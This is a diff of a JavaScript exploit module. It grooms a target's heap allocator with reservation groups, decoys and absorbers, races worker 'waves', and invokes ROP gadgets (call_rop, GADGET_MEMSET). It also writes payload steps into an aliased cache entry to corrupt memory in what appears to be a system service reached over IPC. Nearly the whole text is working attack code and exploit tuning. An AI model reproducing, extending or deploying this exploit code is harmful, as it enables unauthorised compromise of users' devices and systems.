@@ -1,10 +1,11 @@
 import coreRuntime, {waitMs} from "../runtime.mjs";
 import {log, verboseLog, isVerboseLogging} from "../logger.mjs";
-import {formatOpenFootprint, formatStepState, formatWarmupLine, formatWaveOutcome, formatWaveStateLine} from "../log-format.mjs";
+import {formatCounterDeltaVector, formatCounterVector, formatOpenFootprint, formatStepState, formatWaveOutcome, formatWaveStateLine, heapCounterAt} from "../log-format.mjs";
 import {isPathSafeHeader, stepCount} from "../helpers/alias-header.mjs";
-import {openReservationGroupCycle} from "../helpers/group-trace.mjs";
+import {openReservationGroupCycle, openReservationSessionCycle} from "../helpers/group-trace.mjs";
 import {alignClassPageBursts, openClassPageBurst,
     releaseClassPageBurst, releaseClassPageBursts} from "../helpers/class-page.mjs";
+import {runVmCopyWave, stopVmCopyWaveExecutor} from "../helpers/wave-vm.mjs";
 
 const {
     GADGET_MEMSET,
@@ -26,39 +27,140 @@ const {
 } = coreRuntime;
 
 /**
- * Hold reservation groups across the pin and alias phases to condition the 0xD0 free list.
+ * Open the anchor reservation groups just before the candidate storage, so the class-13 slab
+ * they carve sits below the class-51 array the candidate allocates. Closing them right after
+ * the open returns a three-page block directly below the array: the free run the aim derives
+ * from, manufactured instead of inherited.
  *
  * @returns {Promise<object>} Open groups and their allocation-counter footprint, or a failure.
  */
-export async function openPrePinConditioning({config, pktBuf, rootSession}) {
-    if (config.PRE_PIN_GROUPS <= 0) {
-        return {ok: true, skipped: true, groups: []};
-    }
-
-    const before = readAllocationCounters(rootSession, pktBuf);
-    const groups = [];
-
-    for (let groupIndex = 0; groupIndex < config.PRE_PIN_GROUPS; groupIndex++) {
-        const group = openReservationGroupCycle({config, label: "pre-pin-" + groupIndex, pktBuf, rootSession});
-
-        if (group?.ok !== true) {
-            for (const openedGroup of groups) {
-                closeReservationGroup(openedGroup, true, pktBuf);
-            }
-
-            return {ok: false, error: group?.error || "pre-pin reservation group failed"};
-        }
-
-        groups.push(group);
-    }
-
-    const after = readAllocationCounters(rootSession, pktBuf);
+export async function openCandidateAnchor({pktBuf, rootSession}) {
+    /*
+     * The footprint bracket is a verbose trace only: the caller reads ok and groups, and no
+     * decision reads the counters, so normal mode pays no extra cmd-1009 reads.
+     */
+    let before = null;
+    let after = null;
 
     if (isVerboseLogging()) {
-        await verboseLog("PRE-PIN: " + groups.length + " groups held" + formatOpenFootprint(before, after));
+        before = readAllocationCounters(rootSession, pktBuf);
     }
 
-    return {ok: true, skipped: false, groups, before, after};
+    const group = openReservationGroupCycle({pktBuf, rootSession});
+
+    if (group?.ok !== true) {
+        return {ok: false, error: group?.error || "anchor reservation group failed"};
+    }
+
+    if (isVerboseLogging()) {
+        after = readAllocationCounters(rootSession, pktBuf);
+
+        await verboseLog("ANCHOR: 1 group(s) held before the candidate open" +
+            formatOpenFootprint(before, after));
+        await verboseLog("ANCHOR counters: before=" + formatCounterVector(before) +
+            " · after=" + formatCounterVector(after) +
+            " · delta=" + formatCounterDeltaVector(before, after));
+    }
+
+    return {ok: true, groups: [group], before, after};
+}
+
+/**
+ * Release the anchor groups right after the candidate open. Their three-page blocks return to
+ * bin 3 as the head, so the class-2 burst splits one from the bottom and leaves the run.
+ *
+ * Verbose only: the counters before and after the release, so a run whose anchor took a bin-3
+ * block elsewhere can be compared slot by slot with one whose slab sat under the array.
+ */
+export async function closeCandidateAnchor(groups, pktBuf, rootSession = 0) {
+    const closeCount = groups?.length || 0;
+    const trace = isVerboseLogging() && closeCount > 0 && Boolean(rootSession);
+    const before = trace ? readAllocationCounters(rootSession, pktBuf) : null;
+
+    for (const group of groups || []) {
+        closeReservationGroup(group, true, pktBuf);
+    }
+
+    if (isVerboseLogging() && closeCount > 0) {
+        await verboseLog("ANCHOR: released " + closeCount + " group(s) after the candidate open");
+
+        if (trace) {
+            const after = readAllocationCounters(rootSession, pktBuf);
+
+            await verboseLog("ANCHOR close counters: after=" + formatCounterVector(after) +
+                " · delta=" + formatCounterDeltaVector(before, after));
+        }
+    }
+}
+
+/**
+ * Open the decoy reservation group a stock rescue attempt holds below the anchor. It is the
+ * same 59-object class-13 slab as the anchor. The class-55 slab carve that arrives at the sixth
+ * content storage open takes this group's three-page block from bin 3 instead of the overflow
+ * front, so the class-51 slab still carves directly above the anchor. Opening the decoy before
+ * the anchor also absorbs a bin-3 block that would otherwise divert the anchor's own slab.
+ *
+ * @returns {Promise<object>} `{ok, group, before, after}` or a failure; nothing to close on failure.
+ */
+export async function openAnchorDecoy({pktBuf, rootSession}) {
+    let before = null;
+    let after = null;
+
+    if (isVerboseLogging()) {
+        before = readAllocationCounters(rootSession, pktBuf);
+    }
+
+    const group = openReservationGroupCycle({pktBuf, rootSession});
+
+    if (group?.ok !== true) {
+        return {ok: false, error: group?.error || "anchor decoy reservation group failed"};
+    }
+
+    if (isVerboseLogging()) {
+        after = readAllocationCounters(rootSession, pktBuf);
+
+        await verboseLog("ANCHOR DECOY: 1 group(s) held before the anchor" +
+            formatOpenFootprint(before, after));
+        await verboseLog("ANCHOR DECOY counters: before=" + formatCounterVector(before) +
+            " · after=" + formatCounterVector(after) +
+            " · delta=" + formatCounterDeltaVector(before, after));
+    }
+
+    return {ok: true, group, before, after};
+}
+
+/**
+ * Release the decoy group right before the sixth content storage open. Its three-page block
+ * becomes the bin-3 head the class-55 slab carve takes, so the class-51 slab still lands
+ * directly above the anchor. The cleanup path uses `discardAnchorDecoy` instead, with no log.
+ */
+export async function closeAnchorDecoy(group, pktBuf, rootSession = 0) {
+    if (!group) {
+        return;
+    }
+
+    const trace = Boolean(rootSession);
+    const before = trace && isVerboseLogging() ? readAllocationCounters(rootSession, pktBuf) : null;
+
+    closeReservationGroup(group, true, pktBuf);
+
+    await log("ANCHOR DECOY: released the group before the sixth content storage open; the class-55 slab carve takes its block, not the front.");
+
+    if (isVerboseLogging() && trace) {
+        const after = readAllocationCounters(rootSession, pktBuf);
+
+        await verboseLog("ANCHOR DECOY close counters: after=" + formatCounterVector(after) +
+            " · delta=" + formatCounterDeltaVector(before, after));
+    }
+}
+
+/** Close a decoy group that never reached the sixth open; the anchor close follows in cleanup. */
+export function discardAnchorDecoy(group, pktBuf) {
+    if (!group) {
+        return;
+    }
+
+    closeReservationGroup(group, true, pktBuf);
 }
 
 // ----- Candidate storage and cache alias (S13 and S14) -----
@@ -82,6 +184,8 @@ export async function prepareCandidateStorage({
     let failureReason = null;
     let controlHex = "";
     let aliasControlHex = "";
+    let storagePrimeHex = null;
+    let storagePrimeCounters = null;
     let allocationCost = null;
     let openCounters = null;
     let readbackBaselines = null;
@@ -114,15 +218,34 @@ export async function prepareCandidateStorage({
             }
 
             candidateReady = false;
+        } else {
+            /*
+             * The alias read left the storage's bucket-0 descriptor on the ALIAS_OFFSET block, so a
+             * header landing in the storage array would still read back as unchanged. Read offset 0
+             * once more to put the offset-0 block back in the descriptor: the storage becomes a
+             * witness like the pin and the absorber. A failed or mismatched read only retires the
+             * witness; the candidate path is untouched.
+             */
+            const tracePrime = isVerboseLogging();
+            const primeBefore = tracePrime ? readAllocationCounters(rootSession, pktBuf) : null;
+            const storagePrime = helpers.primeStorageOffsetZero({storageHandle});
+            const primeAfter = tracePrime ? readAllocationCounters(rootSession, pktBuf) : null;
+
+            if (storagePrime?.ok === true && storagePrime.hex === controlHex) {
+                storagePrimeHex = storagePrime.hex;
+            }
+
+            if (primeBefore || primeAfter) {
+                storagePrimeCounters = {before: primeBefore, after: primeAfter};
+            }
+
+            if (isVerboseLogging()) {
+                await verboseLog("Storage prime: " +
+                    (storagePrimeHex ? "bytes=" + storagePrimeHex :
+                        "failed · detail=" + (storagePrime?.detail || "mismatch")) + ".");
+            }
         }
     }
-
-    /*
-     * In-wave mode opens the candidate but reads nothing: the read role creates the array
-     * inside the first copy wave, at the heap state that wave builds, instead of at the
-     * inter-wave state every calibrated distance was measured against.
-     */
-    const deferredPrimeRead = config.CANDIDATE_READ_IN_WAVE === true;
 
     if (candidateReady && workerStateSafe) {
         const countersBefore = readAllocationCounters(rootSession, pktBuf);
@@ -137,22 +260,20 @@ export async function prepareCandidateStorage({
         if (!candidateHandle) {
             failureReason = "candidate-storage-open-failed";
         } else {
-            if (!deferredPrimeRead) {
-                const primeBuf = allocPage(0x1000);
-                call_rop(GADGET_MEMSET, primeBuf, 0xA5n, 16n);
-                const primeRead = ipcStorageRead(candidateHandle, 0, 16, primeBuf);
+            const primeBuf = allocPage(0x1000);
+            call_rop(GADGET_MEMSET, primeBuf, 0xA5n, 16n);
+            const primeRead = ipcStorageRead(candidateHandle, 0, 16, primeBuf);
 
-                if (primeRead.error === 0) {
-                    primeHex = helpers.readHexBytes(primeBuf, 16);
-                }
+            if (primeRead.error === 0) {
+                primeHex = helpers.readHexBytes(primeBuf, 16);
+            }
 
-                const primeMatchesControl = primeHex && primeHex === controlHex;
+            const primeMatchesControl = primeHex && primeHex === controlHex;
 
-                if (!primeHex) {
-                    failureReason = "candidate-prime-read-failed";
-                } else if (!primeMatchesControl) {
-                    failureReason = "candidate-prime-mismatch";
-                }
+            if (!primeHex) {
+                failureReason = "candidate-prime-read-failed";
+            } else if (!primeMatchesControl) {
+                failureReason = "candidate-prime-mismatch";
             }
 
             const countersAfter = readAllocationCounters(rootSession, pktBuf);
@@ -178,7 +299,7 @@ export async function prepareCandidateStorage({
          * the largest counter-3 consumer between the candidate open and the alias entry,
          * so a verbose run brackets them with their own counters and logs them as an open.
          */
-        if (candidateHandle && !failureReason && !deferredPrimeRead) {
+        if (candidateHandle && !failureReason) {
             const traceBaselines = isVerboseLogging();
             const baselinesBefore = traceBaselines ? readAllocationCounters(rootSession, pktBuf) : null;
 
@@ -199,13 +320,71 @@ export async function prepareCandidateStorage({
         failureReason = "candidate-not-ready";
     } else if (!failureReason && !candidateHandle) {
         failureReason = "candidate-storage-open-failed";
-    } else if (!failureReason && !primeHex && !deferredPrimeRead) {
+    } else if (!failureReason && !primeHex) {
         failureReason = "candidate-prime-read-failed";
     }
 
     return {ok: true, candidateReady, candidateHandle, primeHex,
-        candidateReadPending: deferredPrimeRead, controlHex,
+        controlHex, storagePrimeHex, storagePrimeCounters,
         aliasControlHex, readbackBaselines, baselinesCounters, allocationCost, openCounters, failureReason};
+}
+
+/**
+ * Open one content storage inside the anchor window and prime its offset-0 block.
+ *
+ * The open consumes a class-51 chunk while the anchor group holds its three-page block at the
+ * free run's front, so it either takes the last stock chunk (the candidate then carves the
+ * slab above the anchor) or carves that slab itself and owns chunk 0, the aim's landing spot.
+ * It is the fifth open of the attempt: a fresh boot's class-55 stock holds exactly five chunks
+ * and its small-class stocks keep five opens inside their chunks, so no side slab interleaves.
+ *
+ * Diagnostic and coverage: an open failure leaves the attempt on the historical path, and a
+ * failed prime keeps the handle open (its class-51 chunk stays taken) but marks the prime
+ * missing so no cross-read ever follows an entry with no block behind it. The counter bracket
+ * always runs: `carved` says whether this open owns chunk 0 of the slab it carved (the aim's
+ * landing spot) or took a stock chunk, and the caller releases a carved absorber before the
+ * candidate open so the candidate takes chunk 0 back.
+ *
+ * @returns {Promise<object>} `{ok, handle, primeHex, carved, error}`; `handle` is open even on a
+ *     failed prime and must be closed by the caller.
+ */
+export async function openAliasAbsorber({helpers, pktBuf, rootSession}) {
+    const before = readAllocationCounters(rootSession, pktBuf);
+    const handle = openContentStorage(rootSession);
+
+    if (!handle) {
+        return {ok: false, handle: 0, primeHex: null, carved: false, error: "absorber-open-failed"};
+    }
+
+    const prime = helpers.primeStorageOffsetZero({storageHandle: handle});
+    const after = readAllocationCounters(rootSession, pktBuf);
+    const carved = didAbsorberCarve(before, after);
+
+    if (isVerboseLogging() && before && after) {
+        await verboseLog("OPEN: label=absorber" + formatOpenFootprint(before, after));
+    }
+
+    if (prime?.ok === true) {
+        if (isVerboseLogging()) {
+            await verboseLog("Absorber storage prime: bytes=" + prime.hex + ".");
+        }
+
+        return {ok: true, handle, primeHex: prime.hex, carved, error: null};
+    }
+
+    return {ok: false, handle, primeHex: null, carved, error: prime?.detail || "absorber-prime-failed"};
+}
+
+/**
+ * An open that carves the class-51 slab lowers the buffer-manager free state (c3) by the
+ * slab's pages; an open served from a stock chunk leaves it flat, as the storage and
+ * auxiliary opens do.
+ */
+function didAbsorberCarve(before, after) {
+    const stateBefore = heapCounterAt(before, 3);
+    const stateAfter = heapCounterAt(after, 3);
+
+    return stateBefore !== null && stateAfter !== null && stateAfter < stateBefore;
 }
 
 /**
@@ -232,7 +411,7 @@ export function prepareDirectAliasState(config) {
  * is allocated afterward, and every copy wave reuses this handle with `cmd 1009`.
  *
  * A pin wave is also a wave: the dirty write, reservation release and path copy churn the
- * allocator. The warm-up schedule adds measured allocator churn before the candidate opens.
+ * allocator.
  *
  * Returns the waves it spent and whether the pin qualified; the caller decides what an
  * unqualified pin means for the rest of the attempt.
@@ -243,7 +422,6 @@ export async function installDirectPin({
     copy,
     dirtyWriteBuf,
     dirtyWritePkt,
-    warmupWaves = 0,
     shouldStop = null,
     onPinHandle = null
 }) {
@@ -253,7 +431,6 @@ export async function installDirectPin({
         dirtyFilePath,
         fragmentBufs,
         gates,
-        markerOffset,
         pinPkt,
         pktBuf,
         rawScheduling,
@@ -273,64 +450,16 @@ export async function installDirectPin({
     let wavesStarted = 0;
     let workerStateSafe = true;
     let pinWaves = 0;
-    let warmupSpent = 0;
     let failureReason = null;
     let diagnostics = null;
     let stateAfter = null;
     let groupTraceLogged = false;
-    let warmupStart = null;
-    let warmupEnd = null;
     let previousPinStateKey = "";
     let frozenPinWaves = 0;
 
-    /*
-     * A sequential open allocates the same 6960-byte object without entering a wave, so
-     * the pin needs no race and no qualification gates. The counters around it still
-     * report the cost, which is the signal that a different build needs a different
-     * PINNING_ALLOCATION_BYTES.
-     */
-    if (config.DIRECT_PIN_IN_WAVE === false) {
-        const beforePin = readAllocationCounters(rootSession, pktBuf);
-
-        pinHandle = openContentStorage(rootSession);
-
-        if (onPinHandle) {
-            onPinHandle(pinHandle || 0);
-        }
-
-        if (!pinHandle) {
-            return {ok: false, pinHandle: 0, pinFirstWaveQualified: false,
-                wavesJoined: 0, wavesStarted: 0, workerStateSafe: true,
-                pinWaves: 0, warmupWaves: 0, waves: 0, diagnostics: null,
-                stateAfter: null, failureReason: "pin-open-failed"};
-        }
-
-        const afterPin = readAllocationCounters(rootSession, pktBuf);
-
-        pinFirstWaveQualified = true;
-
-        if (beforePin && afterPin) {
-            /* Same convention as the wave: free space consumed, so a pin reads positive. */
-            diagnostics = {persistentBytes: Number(beforePin[5]) - Number(afterPin[5])};
-        }
-    }
-
-    /*
-     * One body, two phases: create the pin until it qualifies, then spend the warm-up
-     * waves reusing it. A warm-up wave passes `createPinThisWave = false`, so its own
-     * pin checks are trivially satisfied and it only churns the heap.
-     */
-    while (!shouldStop?.() &&
-        (pinFirstWaveQualified
-            ? warmupSpent < warmupWaves
-            : pinWaves < config.MAX_PIN_WAVES)) {
-        const createPinThisWave = !pinFirstWaveQualified;
-
-        if (createPinThisWave) {
-            pinWaves++;
-        } else {
-            warmupSpent++;
-        }
+    while (!shouldStop?.() && !pinFirstWaveQualified &&
+        pinWaves < config.MAX_PIN_WAVES) {
+        pinWaves++;
 
         if (!writeDirtyData(savedHandle, dirtyFilePath, config.DIRTY_FILE_SIZE,
                             dirtyWriteBuf, dirtyWritePkt)) {
@@ -341,8 +470,7 @@ export async function installDirectPin({
         resetWaveState(waveData.frames, waveData.backups, REQ,
                        waveData.pktBackups, gates, waveExtra);
 
-        const payloadSetup = helpers.configurePayload([], {config, markerOffset,
-            REQ, fragmentBufs, triggerBuf});
+        const payloadSetup = helpers.configurePayload([], {config, REQ, fragmentBufs, triggerBuf});
 
         if (!payloadSetup.configured) {
             failureReason = "payload-setup-failed";
@@ -372,10 +500,9 @@ export async function installDirectPin({
         write64(frameArgSlot(waveData.frames[12].frame,
                              waveData.frames[12].count, sendIndices[12], 0),
                 BigInt(triggerHandle));
-        write32(pinPkt + 0x18n, BigInt(createPinThisWave ? 200 : 1009));
+        write32(pinPkt + 0x18n, 200n);
 
-        const pinRoles = Array.isArray(config.PIN_WORKER_ROLES) && config.PIN_WORKER_ROLES.length
-            ? config.PIN_WORKER_ROLES : config.workerRoles;
+        const pinRoles = config.PIN_WORKER_ROLES;
         const wave = executeWave(waveData.frames, rawScheduling,
                                  workerResources, gates, sendIndices,
                                  pinRoles);
@@ -405,8 +532,7 @@ export async function installDirectPin({
 
         wavesJoined++;
 
-        const result = helpers.analyzeWave(createPinThisWave ? "direct-pin" : "direct-warmup",
-                                           wave, waveData, group, createPinThisWave,
+        const result = helpers.analyzeWave(wave, waveData, group, true,
                                            {...analysis, pinHandle, pinFirstWaveQualified});
         const previousPinHandle = pinHandle;
         pinHandle = result.pinHandle;
@@ -417,25 +543,11 @@ export async function installDirectPin({
 
         pinFirstWaveQualified = result.pinFirstWaveQualified;
 
-        /*
-         * Only the wave that creates the pin measures its cost. A warm-up wave reports
-         * `persistentBytes: null`, so its diagnostics must not overwrite the measurement.
-         */
         if (result.pinDiagnostics?.created) {
             diagnostics = result.pinDiagnostics;
         }
 
         stateAfter = result.counterVector?.after || stateAfter;
-
-        /*
-         * The warm-up span, taken from the vectors the wave analysis already read: the first
-         * warm-up wave's `before` and the last one's `after`. No extra IPC, and it answers the
-         * one question the offset calibration depends on: does the warm-up itself carve a slab.
-         */
-        if (!createPinThisWave) {
-            warmupStart = warmupStart || result.counterVector?.before || null;
-            warmupEnd = result.counterVector?.after || warmupEnd;
-        }
 
         const releaseWasSent = roleSendCode(waveData.frames, 9, sendIndices[9]) === 0;
         closeReservationGroup(group, !releaseWasSent, pktBuf);
@@ -445,15 +557,12 @@ export async function installDirectPin({
          * bytes the group released, which is below the 9728 minimum by construction. Its
          * verdict is `pinFirstWaveQualified`, not the window.
          */
-        const pinWaveAccepted = createPinThisWave
-            ? result.pinFirstWaveQualified === true
-            : result.window === true;
+        const pinWaveAccepted = result.pinFirstWaveQualified === true;
 
         if (isVerboseLogging()) {
-            await verboseLog(formatWaveStateLine(createPinThisWave ? "pin" : "warmup",
-                                                 createPinThisWave ? pinWaves : warmupSpent,
-                                                 pinWaveAccepted, result.rejections,
-                                                 result.counterVector, formatWaveOutcome(result)));
+            await verboseLog(formatWaveStateLine("pin", pinWaves, pinWaveAccepted,
+                                                 result.rejections, result.counterVector,
+                                                 formatWaveOutcome(result)));
         }
 
         /* A pin that answered but missed its window cannot anchor the later copies. */
@@ -505,15 +614,9 @@ export async function installDirectPin({
 
     const pinReady = pinFirstWaveQualified && !failureReason;
 
-    if (warmupSpent > 0 && warmupStart && warmupEnd) {
-        if (isVerboseLogging()) {
-            await verboseLog(formatWarmupLine(warmupSpent, warmupStart, warmupEnd));
-        }
-    }
-
     return {ok: pinReady, pinHandle, pinFirstWaveQualified,
-        wavesJoined, wavesStarted, workerStateSafe, pinWaves, warmupWaves: warmupSpent,
-        waves: pinWaves + warmupSpent, diagnostics, stateAfter,
+        wavesJoined, wavesStarted, workerStateSafe, pinWaves,
+        waves: pinWaves, diagnostics, stateAfter,
         failureReason: failureReason || (pinFirstWaveQualified ? null : "pin-not-qualified")};
 }
 
@@ -557,32 +660,21 @@ export async function installCacheAlias({
     waveState,
     candidateHandle,
     primeHex,
-    controlHex = "",
-    candidateReadPending = false,
-    candidateReadBuf = 0,
     renamePathBuffers = null,
     shouldStop = null
 }) {
     const {
         REQ,
         analysis,
-        dirtyFilePath,
-        dirtyWriteBuf,
-        dirtyWritePkt,
-        fragmentBufs,
-        gates,
-        markerOffset,
         pinPkt,
         pktBuf,
-        rawScheduling,
         rootSession,
         savedHandle,
         sendIndices,
-        triggerBuf,
         triggerHandle,
-        waveData,
-        waveExtra,
-        workerResources
+        vmWave,
+        vmSeries,
+        waveData
     } = copy;
 
     let workerStateSafe = waveState.workerStateSafe;
@@ -590,39 +682,26 @@ export async function installCacheAlias({
     let wavesStarted = waveState.wavesStarted;
     let groupTraceLogged = false;
     let copyGroupDelta = null;
+    let seriesFactory = null;
+    let seriesMember = null;
+    let seriesOuterOpen = false;
     let pinHandle = analysis.pinHandle || 0;
     let pinFirstWaveQualified = analysis.pinFirstWaveQualified === true;
     let candidateCacheNeedsRetirement = false;
     let stoppedByUser = Boolean(shouldStop?.());
-
-    /*
-     * The in-wave read fires on the first copy wave only: the array it creates lives as long
-     * as the candidate storage is open, so re-sending it would add cache traffic without
-     * moving the allocation. `candidatePrimeHex` stays empty until that wave reports back.
-     */
-    let candidateReadPendingState = candidateReadPending === true &&
-        candidateReadBuf !== 0 && candidateHandle > 0;
-    let candidatePrimeHex = primeHex;
 
     let aliasInstalled = false;
     let copyWavesTotal = 0;
     let canaryFlipWaves = 0;
     let canaryTypeFlipWaves = 0;
     let canaryReadFailWaves = 0;
-    /*
-     * What the guards actually held, counted per wave for the burst sweep. A wave is free to
-     * under-deliver its dose without failing a gate, and fewer chunks put the copy buffer farther
-     * from the array: that wave's short says nothing about the run size.
-     */
-    const doseCounters = {waves: 0, full: 0};
     let copyStepsCompleted = 0;
     let copyStepsExpected = 0;
     let copyEndState = null;
     let copyFailureReason = null;
     /*
-     * Pages charged for the burst arm (config `BURST_PAGE_SCHEDULE`). Held for the whole copy
-     * phase and released before this function returns, so attempt N+1 sees the heap it was
-     * calibrated on.
+     * Class-2 pages charged for this attempt's burst. Held for the whole copy phase and
+     * released before this function returns, so attempt N+1 sees the heap it was calibrated on.
      */
     let classPageBursts = [];
     let classPageReady = true;
@@ -633,14 +712,39 @@ export async function installCacheAlias({
         copyFailureCounts[reason] = (copyFailureCounts[reason] || 0) + 1;
     };
 
+    const closeSeriesGroup = () => {
+        if (!seriesMember) {
+            return;
+        }
+
+        closeReservationGroup(seriesMember, seriesOuterOpen, pktBuf);
+        seriesMember = null;
+        seriesOuterOpen = false;
+    };
+
+    const closeSeriesFactory = () => {
+        closeSeriesGroup();
+
+        if (!seriesFactory) {
+            return;
+        }
+
+        closeReservationGroup(seriesFactory, false, pktBuf);
+        seriesFactory = null;
+    };
+
     if (stoppedByUser) {
         copyFailureReason = "stopped-by-user";
     } else if (!workerStateSafe) {
         copyFailureReason = "worker-state-unsafe";
     } else if (!candidateHandle) {
         copyFailureReason = "candidate-storage-unavailable";
-    } else if (!primeHex && !candidateReadPendingState) {
+    } else if (!primeHex) {
         copyFailureReason = "candidate-prime-read-unavailable";
+    } else if (!vmWave?.pool?.launched) {
+        copyFailureReason = "vm-copy-wave-unavailable";
+    } else if (!vmSeries) {
+        copyFailureReason = "vm-copy-series-unavailable";
     }
 
     /*
@@ -677,20 +781,21 @@ export async function installCacheAlias({
                 (Number.isSafeInteger(burst.charged) ? Number(burst.charged).toString(16) : "?"));
 
             if (isVerboseLogging()) {
+                const deltas = classPageBursts
+                    .filter(burst => Array.isArray(burst.before) && Array.isArray(burst.after))
+                    .map(burst => formatCounterDeltaVector(burst.before, burst.after));
+
                 await verboseLog("CLASS PAGE: target=" + burstTarget + " held=" +
                     classPageBursts.length + " opened=" + aligned.opened +
-                    " released=" + aligned.released + " charged=[" + charges.join(",") + "]");
+                    " released=" + aligned.released + " charged=[" + charges.join(",") + "]" +
+                    (deltas.length ? " · delta=[" + deltas.join(" | ") + "]" : ""));
             }
         }
     }
 
-    /*
-     * A pending in-wave read stands in for the prime bytes: the entry exists as soon as the
-     * candidate storage is open, and the read that proves it runs inside the first wave.
-     */
     if (hasCacheAliasPrerequisites(workerStateSafe, candidateHandle,
-                                   primeHex || candidateReadPendingState, stoppedByUser) &&
-        classPageReady) {
+                                   primeHex, stoppedByUser) &&
+        classPageReady && vmWave?.pool?.launched && vmSeries) {
 
         /*
          * The 18-byte leak prefix is the alias offset as 8 bytes little-endian, the
@@ -714,19 +819,35 @@ export async function installCacheAlias({
             copyFailureReason = "invalid-copy-plan";
             noteCopyFailure("invalid-copy-plan");
         } else {
-            let allStepsOk = true;
-
             /*
              * The first field copy can dirty the cache entry even when a later
              * timing gate rejects that wave, so cleanup has to retire it.
              */
             candidateCacheNeedsRetirement = true;
 
-            for (let stepIdx = 0; stepIdx < steps.length &&
+            const staged = vmSeries.prepareSteps(steps);
+            let allStepsOk = true;
+
+            if (staged?.ok !== true) {
+                allStepsOk = false;
+                copyFailureReason = "copy-series-staging-failed";
+                noteCopyFailure(copyFailureReason);
+
+                if (isVerboseLogging()) {
+                    await verboseLog("VM copy series staging failed: " +
+                        String(staged?.error || "unknown"));
+                }
+            } else if (isVerboseLogging()) {
+                await verboseLog("VM copy series: staged " + steps.length +
+                    " payload steps for native preparation");
+            }
+
+            for (let stepIdx = 0; stepIdx < steps.length && allStepsOk &&
                 !stoppedByUser && !shouldStop?.(); stepIdx++) {
-                const step = steps[stepIdx];
                 let stepConfirmed = false;
                 let stepAttempts = 0;
+                let stepWaves = 0;
+                let stepGroupAttempts = 0;
                 let stepWindowFail = 0;
                 let stepPreLow = 0;
                 let stepPathMiss = 0;
@@ -747,37 +868,107 @@ export async function installCacheAlias({
                     !stoppedByUser && !shouldStop?.(); waveAttempt++) {
                     stepAttempts++;
 
-                    if (!writeDirtyData(savedHandle, dirtyFilePath, config.DIRTY_FILE_SIZE,
-                                        dirtyWriteBuf, dirtyWritePkt)) {
-                        stepHardFailure = "dirty-write-failed";
-                        noteCopyFailure(stepHardFailure);
-                        allStepsOk = false; break;
-                    }
-
-                    resetWaveState(waveData.frames, waveData.backups, REQ,
-                                   waveData.pktBackups, gates, waveExtra);
-                    const payloadSetup = helpers.configurePayload(step.bytes, {config,
-                        markerOffset, REQ, fragmentBufs, triggerBuf});
-
-                    if (!payloadSetup.configured) {
-                        stepHardFailure = "payload-setup-failed";
-                        noteCopyFailure(stepHardFailure);
-                        allStepsOk = false; break;
-                    }
-
                     let renameInputBefore = null;
+                    const scratch = vmSeries.prepareScratch({
+                        stepIndex: stepIdx,
+                        savedHandle
+                    });
+
+                    if (scratch?.ok !== true) {
+                        if (isVerboseLogging()) {
+                            await verboseLog("VM copy series scratch failed: " +
+                                String(scratch?.error || "unknown"));
+                        }
+
+                        if (scratch?.failure === "vm-copy-series-failed") {
+                            workerStateSafe = false;
+                            stepHardFailure = "vm-copy-wave-timeout";
+                        } else {
+                            stepHardFailure = scratch?.failure || "reservation-failed";
+                        }
+
+                        noteCopyFailure(stepHardFailure);
+                        allStepsOk = false; break;
+                    }
+
+                    if (!seriesFactory) {
+                        const opened = openReservationSessionCycle({pktBuf, rootSession});
+
+                        if (opened?.ok !== true) {
+                            if (isVerboseLogging()) {
+                                await verboseLog("VM copy series factory failed: " +
+                                    String(opened?.error || "unknown"));
+                            }
+
+                            stepHardFailure = "reservation-failed";
+                            noteCopyFailure(stepHardFailure);
+                            allStepsOk = false; break;
+                        }
+
+                        seriesFactory = opened;
+                    }
+
+                    const groupAttemptLimit = Math.max(1,
+                                                       Number(config.MAX_COPY_GROUP_ATTEMPTS) || 1);
+                    const groupRetryPauseMs = Number(config.GROUP_RETRY_PAUSE_MS) > 0
+                        ? Number(config.GROUP_RETRY_PAUSE_MS) : 0;
+                    let group = null;
+
+                    /*
+                     * Retry only the group build, never the scratch phase above it: the dirty
+                     * write stays outstanding until the next wave's Commit, so rewriting it
+                     * before a wave runs would push the save over its dirty cap. A failed
+                     * native run also closes its cloned member handle before returning.
+                     *
+                     * The strict allocation delta reads a global counter across the 59 creates,
+                     * so a foreign allocation or free in that window fails it; a short pause
+                     * between attempts lets a transient burst of traffic pass.
+                     */
+                    for (let groupAttempt = 1; groupAttempt <= groupAttemptLimit; groupAttempt++) {
+                        stepGroupAttempts++;
+                        group = vmSeries.prepareGroup({factory: seriesFactory, rootSession});
+
+                        if (group?.ok === true) {
+                            break;
+                        }
+
+                        if (isVerboseLogging()) {
+                            verboseLog("VM copy series group failed (attempt " + groupAttempt +
+                                "/" + groupAttemptLimit + "): " +
+                                String(group?.error || "unknown")).catch(() => {});
+                        }
+
+                        /*
+                         * A resident VM run that timed out may still have its worker alive;
+                         * retrying it would race that worker on the same VM instance.
+                         */
+                        if (group?.failure === "vm-copy-series-failed") {
+                            break;
+                        }
+
+                        if (groupAttempt < groupAttemptLimit && groupRetryPauseMs > 0) {
+                            await waitMs(groupRetryPauseMs);
+                        }
+                    }
+
+                    if (group?.ok !== true) {
+                        if (group?.failure === "vm-copy-series-failed") {
+                            workerStateSafe = false;
+                            stepHardFailure = "vm-copy-wave-timeout";
+                        } else {
+                            stepHardFailure = group?.failure || "reservation-failed";
+                        }
+
+                        noteCopyFailure(stepHardFailure);
+                        allStepsOk = false; break;
+                    }
 
                     if (renamePathBuffers && isVerboseLogging()) {
-                        renameInputBefore = helpers.captureRenameInputState(REQ, renamePathBuffers, config.workerRoles);
+                        renameInputBefore = helpers.captureRenameInputState(REQ, renamePathBuffers);
                     }
 
-                    const group = openReservationGroupCycle({config, label: "copy-group-cycle", pktBuf, rootSession});
-
-                    if (!group.ok) {
-                        stepHardFailure = "reservation-failed";
-                        noteCopyFailure(stepHardFailure);
-                        allStepsOk = false; break;
-                    }
+                    seriesMember = group;
+                    seriesOuterOpen = true;
 
                     /* One line per attempt: whether the group carved a fresh slab here too. */
                     if (!groupTraceLogged) {
@@ -790,9 +981,6 @@ export async function installCacheAlias({
                         }
                     }
 
-                    prepareReleaseRequest(REQ[9], waveData.frames,
-                                          sendIndices, group);
-
                     /*
                      * One line per step says which shape ran. Queued without an await, because a
                      * microtask between the group and the wave is what the group trace refuses to pay.
@@ -803,33 +991,47 @@ export async function installCacheAlias({
                             " its own group and releases it.").catch(() => {});
                     }
 
-                    write64(frameArgSlot(waveData.frames[12].frame,
-                                         waveData.frames[12].count, sendIndices[12], 0),
-                            BigInt(triggerHandle));
                     const createPinThisWave = pinHandle === 0;
